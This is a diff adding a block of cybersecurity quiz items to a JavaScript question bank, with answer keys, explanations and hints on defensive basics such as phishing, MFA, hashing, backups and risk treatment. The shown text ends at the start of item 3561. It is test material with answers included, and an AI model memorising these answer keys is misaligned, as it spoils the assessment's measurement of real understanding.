@@ -128,6 +128,40 @@
  *
  * Ids run role-major in the order above; inside a role the ranks run 0-4.
  * Exhibits: 33 questions include an exhibit.
+ * -----------------------------------------------------------------
+ * FOR TRICKY QUESTIONS (Within ids 3501-4000)
+ * ------------------------------------------------------------------
+ * These are the hardest questions of the bank: scenario-based, with
+ * plausible distractors and common misconceptions at every rank.
+ *
+ * Question formats in this file:
+ * - single-answer (290 questions): 4 options, `correct` is one index.
+ *   Correct positions: A=72, B=73, C=73, D=72.
+ * - 'multiple-select' (105 questions): 5 options, exactly TWO correct;
+ *   `correct` is an array of two indexes in ascending order, e.g. [1, 3].
+ * - 'true-false' (105 questions): options are always ["False","True"];
+ *   correct is 1 (True) or 0 (False). 60 True and 45 False.
+ *
+ * Roles: generalist, soc, pentest, grc, security-engineering,
+ * cloud-security, digital-forensics. Ranks 0-4 (Associate, Professional,
+ * Practitioner, Architect, Expert) in every role.
+ * Questions per role:
+ *   generalist: 75
+ *   soc: 75
+ *   pentest: 70
+ *   grc: 70
+ *   security-engineering: 70
+ *   cloud-security: 70
+ *   digital-forensics: 70
+ * Statistics per rank (all roles combined):
+ *   0 = Associate: 100 questions (58 single-answer, 21 multiple-select, 21 true-false; 5 with exhibit)
+ *   1 = Professional: 100 questions (58 single-answer, 21 multiple-select, 21 true-false; 5 with exhibit)
+ *   2 = Practitioner: 100 questions (58 single-answer, 21 multiple-select, 21 true-false; 9 with exhibit)
+ *   3 = Architect: 100 questions (58 single-answer, 21 multiple-select, 21 true-false; 5 with exhibit)
+ *   4 = Expert: 100 questions (58 single-answer, 21 multiple-select, 21 true-false; 5 with exhibit)
+ *
+ * Ids run role-major in the order above; inside a role the ranks run 0-4.
+ * Exhibits: 29 questions include an exhibit.
  */
 
 window.CYBERQUIZ_QUESTIONS = [
@@ -25169,5 +25203,3534 @@ window.CYBERQUIZ_QUESTIONS = [
     options: ["Delete logs early, as a general rule","Document evidence handling procedures","Use unmanaged tools, in most cases","Retain key logs for investigation needs","Avoid planning, under typical conditions"],
     correct: [1, 3], why: "Retaining key logs for investigation needs.",
     hint: "Logs."
+  },
+  {
+    id: 3501, rank: 0, role: "generalist", topic: "Padlock Meaning (Tricky)", difficulty: "BEGINNER",
+    q: "A website shows a padlock icon in the address bar. What does the padlock actually tell you?",
+    options: ["The site owner has been verified as a trustworthy and legitimate organisation, as a rule","Any file you download from the site is guaranteed to be free of viruses","The connection is encrypted, but the site itself could still be malicious, as a rule","The browser vendor has checked the site and approved it as safe for every visitor"],
+    correct: 2, why: "The padlock shows encryption in transit, not trustworthiness.",
+    hint: "Encrypted is not safe."
+  },
+  {
+    id: 3502, rank: 0, role: "generalist", topic: "Private Browsing Visibility", difficulty: "BEGINNER",
+    q: "An employee reads personal email in a private browsing window on a work laptop. Who may still see that activity?",
+    options: ["Nobody, because private browsing deletes every network record of the visit","Only the browser vendor, which keeps a copy of your history on its own servers","Only the websites visited, because private mode hides traffic from employers","The employer, if network monitoring or device management software is in place"],
+    correct: 3, why: "Private mode only stops local history being saved.",
+    hint: "Local only."
+  },
+  {
+    id: 3503, rank: 0, role: "generalist", topic: "CC Versus BCC", difficulty: "BEGINNER",
+    q: "You email 200 customers about an event and put every address in the CC field. What is the main problem?",
+    options: ["Every recipient can see all the other customers' email addresses, as a general rule","The addresses will be encrypted so recipients cannot read the message at all","The message will be flagged as spam by every recipient's mail system, as a rule","The message will be delivered only to the first address listed in the field"],
+    correct: 0, why: "CC exposes addresses to everyone; BCC hides them.",
+    hint: "Who can see the list."
+  },
+  {
+    id: 3504, rank: 0, role: "generalist", topic: "QR Code Sticker", difficulty: "BEGINNER",
+    q: "A parking meter has a sticker with a QR code leading to a payment page. What is the safest assumption?",
+    options: ["A code displayed on public property has been approved by the local authority, as a rule","The sticker may cover the real one, so use the official app or website instead","Scanning is safe as long as the phone has a screen lock enabled, as a rule","QR codes cannot hold malicious links because they are only images, as a rule"],
+    correct: 1, why: "Criminals paste fake QR stickers over real ones.",
+    hint: "Sticker over sticker."
+  },
+  {
+    id: 3505, rank: 0, role: "generalist", topic: "Public USB Charging (Tricky)", difficulty: "BEGINNER",
+    q: "Your phone battery is low in an airport. Which option carries the greatest risk?",
+    options: ["Plugging into a free public USB charging port you did not bring yourself, as a rule","Turning the phone off and charging it from your own mains adapter, as a rule","Using your own charger and cable in a mains wall socket at the gate","Using a battery pack that you own and have used on previous trips, as a rule"],
+    correct: 0, why: "Public USB ports can be tampered with to move data.",
+    hint: "Unknown port."
+  },
+  {
+    id: 3506, rank: 0, role: "generalist", topic: "Antivirus Overconfidence", difficulty: "BEGINNER",
+    q: "A user says, 'I have antivirus, so I can open any attachment.' What is wrong with this belief?",
+    options: ["Antivirus cannot scan email at all, so it adds no protection to attachments, as a rule","Antivirus works only on files that have been saved to a removable USB drive","Antivirus misses some new threats, so unexpected attachments still need caution","Antivirus blocks attachments automatically but only when they are PDF files"],
+    correct: 2, why: "No tool catches everything; behaviour still matters.",
+    hint: "Not perfect."
+  },
+  {
+    id: 3507, rank: 0, role: "generalist", topic: "Brief Absence Habit", difficulty: "BEGINNER",
+    q: "You leave your desk for two minutes in an open-plan office. What is the best habit?",
+    options: ["Lock the screen only when you leave your desk for more than an hour, as a rule","Rely on the automatic timeout, which covers any short absence from the desk","Turn the monitor off, which has exactly the same effect as locking the session","Lock your screen every time you leave, even for a short time"],
+    correct: 3, why: "Short absences are enough for misuse. Correct: lock your screen every time you leave.",
+    hint: "Every time."
+  },
+  {
+    id: 3508, rank: 0, role: "generalist", topic: "Password Manager Doubt", difficulty: "BEGINNER",
+    q: "A colleague refuses a password manager because 'all passwords in one place is a single point of failure'. Which reply is most accurate?",
+    options: ["Managers store only usernames, so a breach would expose nothing useful, under typical conditions in practice","The risk is real but smaller than weak or reused passwords, especially with a strong master password and MFA, as a rule","Memorising a few passwords is safer because it needs no technology at all, under typical conditions in practice","Password managers are never breached, so that single point of failure does not exist, although exceptions can occur"],
+    correct: 1, why: "Compare risks; a manager usually reduces net risk.",
+    hint: "Weigh it."
+  },
+  {
+    id: 3509, rank: 0, role: "generalist", topic: "Unrequested Approval Prompt", difficulty: "BEGINNER",
+    q: "You receive a sign-in approval prompt on your phone that you did not trigger. What should you do?",
+    options: ["Deny it and report it, because someone may know your password","Approve it, since it only checks that your own device is working properly","Approve it once so that the repeated prompts stop appearing on the phone","Ignore it, because it will expire by itself and cause no harm, in practice"],
+    correct: 0, why: "An unrequested prompt means someone is trying to log in.",
+    hint: "Deny and report."
+  },
+  {
+    id: 3510, rank: 0, role: "generalist", type: "multiple-select", topic: "Phishing Truths", difficulty: "BEGINNER",
+    q: "Which TWO statements about phishing are true?",
+    options: ["Phishing messages always contain spelling mistakes, although exceptions can occur","It can arrive by text message or phone call as well as email, as a rule","A message from a colleague's compromised account can still be phishing, as a rule","A link whose text shows a trusted name always leads to that site, in most cases","A message that uses your name cannot be phishing, as is common in many organisations"],
+    correct: [1, 2], why: "Phishing uses many channels, and trusted accounts can be hijacked.",
+    hint: "Not only email."
+  },
+  {
+    id: 3511, rank: 0, role: "generalist", type: "multiple-select", topic: "Lost Laptop Protection", difficulty: "BEGINNER",
+    q: "Which TWO measures best protect data on a laptop that is stolen?",
+    options: ["A strong sign-in password with automatic lock","Keeping the password on a note in the laptop bag, as a rule","Full disk encryption enabled before the theft, in most cases","Naming sensitive files with the word 'private', as a rule","Relying on a screen saver that has no password"],
+    correct: [0, 2], why: "Encryption plus a strong lock stops casual access.",
+    hint: "Before the theft."
+  },
+  {
+    id: 3512, rank: 0, role: "generalist", type: "multiple-select", topic: "Personal Data Examples", difficulty: "BEGINNER",
+    q: "Which TWO are normally personal data under privacy laws?",
+    options: ["A device identifier linked to a named user, as a rule","A generic mailbox name such as info@, as a general rule","A company's public registration number, as a rule","An email address that identifies a particular person","Anonymous statistics with no individual identifiable"],
+    correct: [0, 3], why: "Data that identifies a person, directly or indirectly, is personal.",
+    hint: "Identifies someone."
+  },
+  {
+    id: 3513, rank: 0, role: "generalist", type: "true-false", topic: "Trusted Account Phish", difficulty: "BEGINNER",
+    q: "A message sent from a colleague's real account cannot be phishing.",
+    options: ["False","True"],
+    correct: 0, why: "Compromised accounts are used to send convincing phishing.",
+    hint: "Accounts get hijacked."
+  },
+  {
+    id: 3514, rank: 0, role: "generalist", type: "true-false", topic: "Browser History Reach", difficulty: "BEGINNER",
+    q: "Clearing browser history removes your visits from your employer's network logs.",
+    options: ["False","True"],
+    correct: 0, why: "Clearing history affects only the device, not network logs.",
+    hint: "Device versus network."
+  },
+  {
+    id: 3515, rank: 0, role: "generalist", type: "true-false", topic: "Safe Account Request", difficulty: "BEGINNER",
+    q: "A genuine bank will never ask you during a phone call to move your money to a 'safe account'.",
+    options: ["False","True"],
+    correct: 1, why: "This is a standard scam pattern that real banks do not use.",
+    hint: "Classic scam."
+  },
+  {
+    id: 3516, rank: 1, role: "generalist", topic: "Hashed or Encrypted", difficulty: "INTERMEDIATE",
+    q: "A developer says passwords are 'encrypted with SHA-256'. What is the most accurate correction?",
+    options: ["SHA-256 is symmetric encryption, so the key must be protected carefully, as a general rule","SHA-256 is asymmetric encryption, so the private key must be protected","SHA-256 is an encoding scheme that anyone can reverse with no effort, although exceptions can occur","SHA-256 is a hash that cannot be decrypted, so say hashed, and it still needs a salt, as a rule"],
+    correct: 3, why: "Hashes are one-way; fast unsalted hashes are weak for passwords.",
+    hint: "Hash not encryption."
+  },
+  {
+    id: 3517, rank: 1, role: "generalist", topic: "Vulnerability Versus Exploit", difficulty: "INTERMEDIATE",
+    q: "Which statement correctly distinguishes a vulnerability from an exploit?",
+    options: ["A vulnerability is any form of malware, while an exploit is a firewall rule, as a rule","A vulnerability is a weakness, while an exploit is a technique or code that uses it","They are the same thing, described with different words by different teams, as a rule","A vulnerability is an attack already in progress, while an exploit is a vendor patch"],
+    correct: 1, why: "Weakness versus the method that abuses it. Correct: a vulnerability is a weakness.",
+    hint: "Weakness and tool."
+  },
+  {
+    id: 3518, rank: 1, role: "generalist", topic: "Low Likelihood Severe Impact", difficulty: "INTERMEDIATE",
+    q: "A risk is rated low likelihood and severe impact. A manager says to ignore it. What is the best response?",
+    options: ["Agree, because any low-likelihood risk can be safely ignored by management","Treat it as critical and fund full mitigation without any further analysis","Rare severe risks can still be unacceptable, so a documented decision is needed","Agree, because only likelihood matters when a risk is being rated, as a general rule"],
+    correct: 2, why: "Impact matters; accept, transfer or mitigate deliberately.",
+    hint: "Not automatic."
+  },
+  {
+    id: 3519, rank: 1, role: "generalist", topic: "HTTPS Inspection Concern", difficulty: "INTERMEDIATE",
+    q: "A company proxy decrypts HTTPS traffic for inspection. What is a legitimate concern?",
+    options: ["The proxy sees decrypted traffic and becomes a high-value target needing strong protection","Inspection makes websites load over an unencrypted connection for everyone, in practice","The proxy removes the need for endpoint protection on user devices, in most environments","Decryption is impossible, so the proxy only ever sees the domain names, as a general rule"],
+    correct: 0, why: "Centralised decryption concentrates sensitive data.",
+    hint: "Concentration."
+  },
+  {
+    id: 3520, rank: 1, role: "generalist", topic: "Ransomware Primary Impact", difficulty: "INTERMEDIATE",
+    q: "Ransomware encrypts hospital records but copies nothing out. Which security property is primarily affected?",
+    options: ["Confidentiality, because encrypted files are always disclosed to the attacker","Authenticity, because the hospital name is changed on every record, as a rule","Availability, because staff cannot access the records, although exceptions can occur","Non-repudiation, because the malware also encrypts the audit logs, as a rule"],
+    correct: 2, why: "Without exfiltration the main impact is loss of access.",
+    hint: "Access lost."
+  },
+  {
+    id: 3521, rank: 1, role: "generalist", topic: "Patch Priority Nuance", difficulty: "INTERMEDIATE",
+    q: "Two flaws exist. A critical flaw sits on an isolated lab PC. A high flaw sits on an internet-facing server that is being exploited. Which is fixed first?",
+    options: ["The lab PC flaw, because a critical rating outranks high in every case, as a rule","Whichever flaw was reported first, since order of discovery decides priority","Neither, until the next monthly patch cycle is scheduled","The internet-facing server flaw, because it is exposed and actively exploited, as a rule"],
+    correct: 3, why: "Exposure and exploitation raise priority above the raw score.",
+    hint: "Context."
+  },
+  {
+    id: 3522, rank: 1, role: "generalist", topic: "Access Copying Shortcut", difficulty: "INTERMEDIATE",
+    q: "A manager asks IT to give a new starter 'the same access as the person who left' to save time. What is the main risk?",
+    options: ["Copied accounts always lock automatically after one day of use, in practice","The leaver may have accumulated access the new role does not need, as a rule","It breaks the password policy for the new starter immediately, in practice","Access permissions cannot be copied between different people at all, as a rule"],
+    correct: 1, why: "Role-based access should come from the new job, not a copy.",
+    hint: "Accumulation."
+  },
+  {
+    id: 3523, rank: 1, role: "generalist", topic: "Log Tampering Concern", difficulty: "INTERMEDIATE",
+    q: "Which log storage design best protects evidence from an attacker who gains admin rights on a server?",
+    options: ["Keep logs on the server but compress them every night, as is common in many organisations","Forward logs in near real time to a separate system the server's admins cannot edit, as a rule","Email a copy of the logs to the server administrator once a week, although exceptions can occur","Keep logs on the server and make the folder read-only for administrators, in many situations"],
+    correct: 1, why: "Off-box logging resists tampering by a local admin.",
+    hint: "Separate system."
+  },
+  {
+    id: 3524, rank: 1, role: "generalist", topic: "Backup That Fails", difficulty: "INTERMEDIATE",
+    q: "A company backs up nightly to a network share that the file server can write to. Ransomware encrypts the server. Why might the backups be lost too?",
+    options: ["Network shares are excluded from encryption by ransomware by design, as is common in many organisations","Backups cannot be encrypted by malware because they are stored as files","Nightly backups are always deleted by the operating system after a week","The share was reachable with the same credentials, so ransomware could encrypt the backups, as a rule"],
+    correct: 3, why: "Backups need isolation from production credentials.",
+    hint: "Reachable backups."
+  },
+  {
+    id: 3525, rank: 1, role: "generalist", type: "multiple-select", topic: "Strong Authentication Facts", difficulty: "INTERMEDIATE",
+    q: "Which TWO statements about multi-factor authentication are correct?",
+    options: ["MFA makes password quality irrelevant, under typical conditions in practice","Any second factor gives identical protection, under typical conditions in practice","MFA can still be bypassed by tricking users into approving prompts","A one-time code sent by SMS is weaker than a phishing-resistant security key, as a rule","MFA prevents all account takeover, under typical conditions in practice"],
+    correct: [2, 3], why: "MFA strength varies and prompt abuse works. Correct includes: mFA can still be bypassed.",
+    hint: "Not equal."
+  },
+  {
+    id: 3526, rank: 1, role: "generalist", type: "multiple-select", topic: "Social Engineering Defences", difficulty: "INTERMEDIATE",
+    q: "Which TWO controls best reduce the success of voice-based social engineering?",
+    options: ["A rule that passwords are never given by phone, as a rule","Asking the caller to read out a code from the caller ID","Answering only calls shown as internal, in many situations","Trusting callers who know the employee's name, as a rule","Call-back verification using a known number"],
+    correct: [0, 4], why: "Verify independently and never share secrets.",
+    hint: "Verify out of band."
+  },
+  {
+    id: 3527, rank: 1, role: "generalist", type: "multiple-select", topic: "Risk Treatment Pairs", difficulty: "INTERMEDIATE",
+    q: "Which TWO pairings of risk and treatment are correct?",
+    options: ["Writing a policy accepts the risk, under typical conditions","Buying cyber insurance transfers part of the financial impact","Retaining the risk transfers it, although exceptions can occur","Disabling an unused internet-facing service avoids the exposure","Ignoring the finding mitigates it, although exceptions can occur"],
+    correct: [1, 3], why: "Avoid, transfer, mitigate, accept.",
+    hint: "Four treatments."
+  },
+  {
+    id: 3528, rank: 1, role: "generalist", type: "true-false", topic: "Encryption Equals Integrity", difficulty: "INTERMEDIATE",
+    q: "Encrypting a file also proves that nobody has altered it.",
+    options: ["False","True"],
+    correct: 0, why: "Encryption protects confidentiality; integrity needs hashes or signatures.",
+    hint: "Different property."
+  },
+  {
+    id: 3529, rank: 1, role: "generalist", type: "true-false", topic: "Zero-Day Meaning (Tricky)", difficulty: "INTERMEDIATE",
+    q: "A zero-day vulnerability is one that is exploited before a fix is available.",
+    options: ["False","True"],
+    correct: 1, why: "The vendor has had zero days to prepare a patch.",
+    hint: "Before the patch."
+  },
+  {
+    id: 3530, rank: 1, role: "generalist", type: "true-false", topic: "Strong Password Expiry", difficulty: "INTERMEDIATE",
+    q: "Forcing users to change strong passwords every 30 days is current best practice.",
+    options: ["False","True"],
+    correct: 0, why: "Frequent forced changes encourage weak patterns; change on suspected compromise.",
+    hint: "Modern guidance."
+  },
+  {
+    id: 3531, rank: 2, role: "generalist", topic: "Header Reading Trap", difficulty: "ADVANCED",
+    exhibit: "From: Payroll <payroll@company.example>\nReply-To: payroll-help@company-payroll.example\nAuthentication-Results: spf=fail dkim=none dmarc=fail\nSubject: Action required: payroll update",
+    q: "Based on this email header, which conclusion is best supported?",
+    options: ["The message passed every check and can be trusted because the domain looks right, in most environments","The message is genuine because the subject mentions a payroll update, as is common in many organisations","The message failed sender authentication and its reply address differs, so it is likely spoofed, as a rule","The message is safe because it was delivered into the inbox folder"],
+    correct: 2, why: "A failed SPF check and a different Reply-To are spoofing signs.",
+    hint: "Read Authentication-Results."
+  },
+  {
+    id: 3532, rank: 2, role: "generalist", topic: "False Negative Meaning", difficulty: "ADVANCED",
+    q: "A scanner reports no vulnerabilities on a server that is in fact missing a critical patch. What is this outcome called?",
+    options: ["A false negative, because a real issue was not reported, in many situations","A false positive, because the scanner reported nothing for that server","A true positive, because the scan completed successfully without errors","A true negative, because the server passed the scan with no results"],
+    correct: 0, why: "Missing a real issue is a false negative.",
+    hint: "Missed issue."
+  },
+  {
+    id: 3533, rank: 2, role: "generalist", topic: "Salt Purpose", difficulty: "ADVANCED",
+    q: "What is the main purpose of adding a unique salt to each password before hashing?",
+    options: ["It makes brute force guessing of any single hash completely impossible, as a general rule","It lets the system recover the original password whenever it is needed, under typical conditions","It makes identical passwords hash differently and defeats precomputed lookup tables, as a rule","It encrypts the hash so that it cannot be stolen from the database, in most organisations"],
+    correct: 2, why: "Salts stop reuse of precomputed tables across users.",
+    hint: "Different hashes."
+  },
+  {
+    id: 3534, rank: 2, role: "generalist", topic: "Backup Restore Test", difficulty: "ADVANCED",
+    q: "A company reports 100% successful nightly backup jobs. What is the main gap in this assurance?",
+    options: ["Nightly jobs are weaker than hourly jobs in every possible case, as is common in many organisations","Successful jobs do not prove the data can actually be restored within the required time, as a rule","Backup jobs cannot report success unless the data has been corrupted, under typical conditions","A successful job proves the backup is encrypted and stored correctly, under typical conditions"],
+    correct: 1, why: "Only a restore test proves recoverability.",
+    hint: "Test the restore."
+  },
+  {
+    id: 3535, rank: 2, role: "generalist", topic: "Segmentation Misconception", difficulty: "ADVANCED",
+    q: "A firm places all servers in a separate subnet but allows any traffic between that subnet and user PCs. What is the best description?",
+    options: ["Full segmentation, because the servers have their own separate subnet, as a rule","The design is stronger than a flat network in every respect","Segmentation is complete as long as a firewall exists somewhere, in practice","Separate addressing without restrictive rules gives little real segmentation"],
+    correct: 3, why: "Segmentation needs enforced traffic rules.",
+    hint: "Rules matter."
+  },
+  {
+    id: 3536, rank: 2, role: "generalist", topic: "Risk Appetite Conflict", difficulty: "ADVANCED",
+    q: "A project needs a control that costs more than the expected annual loss it prevents. What does a purely financial view suggest?",
+    options: ["The control is not cost justified, although other factors such as law may still require it","The control must always be bought regardless of what it costs, under typical conditions","Expected loss is irrelevant to any control decision, as is common in many organisations","The risk should be ignored and left out of the register, although exceptions can occur"],
+    correct: 0, why: "Cost-benefit informs but legal duties can override.",
+    hint: "Compare costs."
+  },
+  {
+    id: 3537, rank: 2, role: "generalist", topic: "Alert Triage Exhibit", difficulty: "ADVANCED",
+    exhibit: "ALERT: privileged group change\nHost: DC02\nAccount svc-print added to Domain Admins at 02:14\nChange ticket: none",
+    q: "Using this alert, what is the best next step?",
+    options: ["Check the change records and contact the owner of the account, since a privileged change had no ticket, in most cases","Close it as a false positive because the account name looks like a service account, although exceptions can occur","Ignore it until the weekly review because it occurred during the night, in most cases and in normal conditions","Delete the account immediately without any further checks"],
+    correct: 0, why: "Unticketed privilege change needs verification before action.",
+    hint: "Verify first."
+  },
+  {
+    id: 3538, rank: 2, role: "generalist", topic: "Retention Dilemma", difficulty: "ADVANCED",
+    q: "A team wants to keep all customer logs for ten years 'just in case'. Which privacy principle does this conflict with?",
+    options: ["Non-repudiation, because old logs could no longer be digitally signed, as a rule","Availability, because the logs would be too hard to find after ten years","Integrity, because logs always change as they grow older, in most organisations","Storage limitation, because data should not be kept longer than needed, as a rule"],
+    correct: 3, why: "Keep personal data only as long as needed. Correct: storage limitation.",
+    hint: "Keep only as long as needed."
+  },
+  {
+    id: 3539, rank: 2, role: "generalist", topic: "Vendor Assurance Trap", difficulty: "ADVANCED",
+    q: "A supplier offers an ISO 27001 certificate as proof its service is secure for your use. What is the best caveat?",
+    options: ["ISO certificates replace the need for a security clause in the contract, as a rule","ISO certificates cover every product the supplier sells to customers","Check the certificate's scope to see whether your service is covered, as a general rule","ISO certificates prove that no breach will ever occur at the supplier, as a rule"],
+    correct: 2, why: "Scope statements define what was assessed. Correct: check the certificate's scope.",
+    hint: "Check scope."
+  },
+  {
+    id: 3540, rank: 2, role: "generalist", type: "multiple-select", topic: "Phishing Resistant MFA", difficulty: "ADVANCED",
+    q: "Which TWO authentication methods are generally phishing-resistant?",
+    options: ["An authenticator code typed into a page, as a rule","An emailed approval link, in most cases","A passkey tied to the real site, as a rule","An SMS one-time code, as a general rule","A FIDO2 security key, as a rule"],
+    correct: [2, 4], why: "Origin-bound credentials will not work on fake sites.",
+    hint: "Bound to the site."
+  },
+  {
+    id: 3541, rank: 2, role: "generalist", type: "multiple-select", topic: "Incident Evidence Care", difficulty: "ADVANCED",
+    q: "Which TWO actions help preserve evidence on a suspected compromised laptop?",
+    options: ["Reboot it repeatedly to see if issues return, as a rule","Record the time and actions taken","Run cleanup tools to remove suspicious files","Reinstall the operating system first, as a rule","Isolate it from the network without powering it off, as a rule"],
+    correct: [1, 4], why: "Preserve volatile data and document actions. Correct includes: record the time and actions taken.",
+    hint: "Do not wipe."
+  },
+  {
+    id: 3542, rank: 2, role: "generalist", type: "multiple-select", topic: "Data Classification Habits", difficulty: "ADVANCED",
+    q: "Which TWO behaviours show good handling of confidential documents?",
+    options: ["Remove them from shared locations once finished","Mark and share them only through approved channels, as a rule","Email them to a personal account to work at home, as a rule","Print copies and leave them on the shared printer, in practice","Store them in a public cloud folder with an unlisted link"],
+    correct: [0, 1], why: "Handle according to classification.",
+    hint: "Approved channels."
+  },
+  {
+    id: 3543, rank: 2, role: "generalist", type: "true-false", topic: "Vulnerability Score Meaning", difficulty: "ADVANCED",
+    q: "A vulnerability with a high severity score always has the highest remediation priority.",
+    options: ["False","True"],
+    correct: 0, why: "Exposure, exploitation and asset value change priority.",
+    hint: "Context matters."
+  },
+  {
+    id: 3544, rank: 2, role: "generalist", type: "true-false", topic: "MFA Fatigue Defence", difficulty: "ADVANCED",
+    q: "Number matching in an authenticator app can reduce the success of prompt-bombing attacks.",
+    options: ["False","True"],
+    correct: 1, why: "Users must enter a code shown on the login screen.",
+    hint: "Match the number."
+  },
+  {
+    id: 3545, rank: 2, role: "generalist", type: "true-false", topic: "Hash Collision Reality", difficulty: "ADVANCED",
+    q: "A cryptographic hash can be reversed with the right key.",
+    options: ["False","True"],
+    correct: 0, why: "Hashes are one-way and do not use keys. So the statement is false.",
+    hint: "One way."
+  },
+  {
+    id: 3546, rank: 3, role: "generalist", topic: "Risk Assessment Pitfall", difficulty: "EXPERT",
+    q: "A team multiplies likelihood and impact scores of 1-5 to rank risks. A risk scoring 5x1 ties with 1x5. What is the most important caveat?",
+    options: ["Ties show that the two risks are in fact identical in every way, as is common in many organisations","Equal scores can hide very different risks, so judgement and context are still needed, as a rule","Multiplication is always more accurate than using a risk matrix, as is common in many organisations","The scores are exact probabilities and can be added together safely, although exceptions can occur"],
+    correct: 1, why: "Ordinal scores are not measurements. Correct: equal scores can hide very different risks.",
+    hint: "Do not over-trust."
+  },
+  {
+    id: 3547, rank: 3, role: "generalist", topic: "Defence in Depth Test", difficulty: "EXPERT",
+    q: "A design uses three controls, but all rely on the same identity provider account. What weakness does this show?",
+    options: ["Defence in depth requires every layer to use identical controls, under typical conditions","Three controls are always stronger than one control, whatever they share, as a rule","A common dependency means one compromised account may defeat all three layers, in most cases","The layers are independent because they have different product names"],
+    correct: 2, why: "Layers must not share a single point of failure.",
+    hint: "Common failure."
+  },
+  {
+    id: 3548, rank: 3, role: "generalist", topic: "Exception Without End", difficulty: "EXPERT",
+    q: "A security exception was granted 'until the migration' but the migration was cancelled. What is the best action?",
+    options: ["Leave it as it is because it was approved at the time it was requested, in many situations","Reassess it with a new owner and an end date, as the original condition no longer exists","Convert it into a permanent policy change without any further review","Close it silently since the project it related to has ended, under typical conditions"],
+    correct: 1, why: "Exceptions expire when their basis disappears. Correct: reassess it with a new owner and an end date.",
+    hint: "Reassess."
+  },
+  {
+    id: 3549, rank: 3, role: "generalist", topic: "Detect Versus Prevent", difficulty: "EXPERT",
+    q: "A control logs every attempt to access a restricted database but cannot block it. How is it best classified?",
+    options: ["A corrective control, because it restores data after an incident, as a general rule","A preventive control, because it records every access attempt","A deterrent control, because the logs are encrypted in storage, in most organisations","A detective control, because it identifies activity after or as it occurs, as a rule"],
+    correct: 3, why: "Logging detects; it does not block. Correct: a detective control.",
+    hint: "Detect."
+  },
+  {
+    id: 3550, rank: 3, role: "generalist", topic: "Crypto Key Compromise", difficulty: "EXPERT",
+    q: "A signing key is suspected stolen. What is the most important first decision?",
+    options: ["Revoke the key and issue a new one, then reassess what was signed during the exposure","Delete the logs showing how and when the key was used, although exceptions can occur","Keep using it until a replacement is purchased next quarter, in most environments","Change the file names of everything signed with it, although exceptions can occur"],
+    correct: 0, why: "Revocation limits further misuse. Correct: revoke the key and issue a new one.",
+    hint: "Revoke."
+  },
+  {
+    id: 3551, rank: 3, role: "generalist", topic: "Shared Responsibility Gap", difficulty: "EXPERT",
+    q: "A team assumes their SaaS provider handles all access reviews. What is the likely gap?",
+    options: ["Access reviews are not needed in software as a service, under typical conditions","The provider reviews each customer's user access by default, in most cases","The provider is liable for all customer misconfiguration","The customer usually still owns who has access and must review it, as a rule"],
+    correct: 3, why: "Identity and access remain customer duties. Correct: the customer usually still owns who has access.",
+    hint: "Your users."
+  },
+  {
+    id: 3552, rank: 3, role: "generalist", topic: "Incident Trigger Exhibit", difficulty: "EXPERT",
+    exhibit: "Metric        Target  Actual\nTime to detect  4h      19h\nTime to contain 6h      5h\nIncidents/month n/a     7",
+    q: "Given these metrics, which conclusion is most defensible?",
+    options: ["The incident count alone shows that the controls are failing","Everything is on target, so no investment is needed, under typical conditions in practice","Detection is slow relative to the target, so improving telemetry coverage is justified, as a rule","Containment is the main problem because it is the largest number, under typical conditions in practice"],
+    correct: 2, why: "Compare actuals to targets before drawing conclusions.",
+    hint: "Compare to target."
+  },
+  {
+    id: 3553, rank: 3, role: "generalist", topic: "Insider Monitoring Balance", difficulty: "EXPERT",
+    q: "Which approach to monitoring employee activity best balances security and privacy?",
+    options: ["Monitor nothing at all to avoid any privacy concern, as a general rule","Monitor defined high-risk activity under a documented policy with oversight","Let each manager monitor staff in whatever way they see fit, as a rule","Record all keystrokes silently for every employee all the time"],
+    correct: 1, why: "Proportionate, transparent monitoring is defensible.",
+    hint: "Proportionate."
+  },
+  {
+    id: 3554, rank: 3, role: "generalist", topic: "Zero Trust Misreading", difficulty: "EXPERT",
+    q: "Which statement about zero trust is most accurate?",
+    options: ["It removes implicit trust based on network location and verifies each request","It means trusting nobody, so no access is ever granted to anyone, as a rule","It is a single product that replaces the firewall entirely, in most environments","It applies only to remote workers connecting from home, in most environments"],
+    correct: 0, why: "Zero trust is a model, not a product.",
+    hint: "Model."
+  },
+  {
+    id: 3555, rank: 3, role: "generalist", type: "multiple-select", topic: "Valid Risk Treatments", difficulty: "EXPERT",
+    q: "Which TWO actions reduce risk by lowering likelihood?",
+    options: ["Buying insurance","Writing a policy that nobody reads","Accepting the risk in a register","Requiring MFA for sign-in","Applying a security patch, as a rule"],
+    correct: [3, 4], why: "Patching and MFA make attacks less likely. Correct includes: requiring MFA for sign-in.",
+    hint: "Reduce chance."
+  },
+  {
+    id: 3556, rank: 3, role: "generalist", type: "multiple-select", topic: "Reliable Evidence Practices", difficulty: "EXPERT",
+    q: "Which TWO make investigation evidence more reliable?",
+    options: ["Verbal recollection of events months later","Evidence stored on a personal phone","Edits made to files to add notes, as a rule","A documented chain of custody, as a rule","Hash values recorded at collection"],
+    correct: [3, 4], why: "Integrity and custody support reliability. Correct includes: a documented chain of custody.",
+    hint: "Hash and custody."
+  },
+  {
+    id: 3557, rank: 3, role: "generalist", type: "multiple-select", topic: "Resilience Planning", difficulty: "EXPERT",
+    q: "Which TWO actions improve recovery from a major outage?",
+    options: ["Define recovery time and data loss targets, as a rule","Avoid exercises to prevent disruption","Assume vendors will restore everything, as a rule","Test restoration of critical services, as a rule","Store the only runbook on the failed system, as a rule"],
+    correct: [0, 3], why: "Tested plans with targets recover faster. Correct includes: test restoration of critical services.",
+    hint: "Test it."
+  },
+  {
+    id: 3558, rank: 3, role: "generalist", type: "true-false", topic: "Risk Acceptance Owner", difficulty: "EXPERT",
+    q: "A risk should be formally accepted by the person with authority over the affected business area.",
+    options: ["False","True"],
+    correct: 1, why: "Acceptance belongs with those accountable for the outcome.",
+    hint: "Owner decides."
+  },
+  {
+    id: 3559, rank: 3, role: "generalist", type: "true-false", topic: "Policy Equals Control", difficulty: "EXPERT",
+    q: "Writing a policy that forbids a risky action is the same as implementing a technical control.",
+    options: ["False","True"],
+    correct: 0, why: "Policies need enforcement and monitoring. So the statement is false.",
+    hint: "Policy is not control."
+  },
+  {
+    id: 3560, rank: 3, role: "generalist", type: "true-false", topic: "Backup Equals Archive", difficulty: "EXPERT",
+    q: "A backup is the same thing as an archive.",
+    options: ["False","True"],
+    correct: 0, why: "Backups support recovery; archives support long-term retention.",
+    hint: "Different purpose."
+  },
+  {
+    id: 3561, rank: 4, role: "generalist", topic: "Board Risk Appetite", difficulty: "EXPERT",
